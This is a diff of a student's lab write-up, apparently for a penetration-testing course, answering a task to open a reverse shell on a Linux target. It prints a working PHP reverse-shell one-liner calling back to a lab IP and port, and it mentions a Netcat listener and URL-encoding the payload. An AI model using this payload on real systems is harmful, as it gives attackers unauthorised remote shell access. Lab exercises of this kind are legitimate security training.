@@ -49,4 +49,4 @@ A: Make sure your Netcat listener is still running. On Windows, I used an Admini
 
 Q: Hit the internet, see if you can create a python2,3 or php reverse shell on any of the linux targets. Provide a screenshot similar to the one below as well as the full text of the command used and the results of the id command invoked on the rocky through the reverse shell.
 
-A: I used https://www.revshells.com/ and got *php -r '$sock=fsockopen("10.0.17.101",4449);exec("sh <&3 >&3 2>&3");'*. I used PHP since Python3 wasn't enabled on Pippin. I also found a URL encoder so I could easily paste it in. This
+A: I used https://www.revshells.com/ and got *php -r '$sock=fsockopen("10.0.17.101",4449);exec("sh <&3 >&3 2>&3");'*. I used PHP since Python3 wasn't enabled on Pippin. I also found a URL encoder so I could easily paste it in.
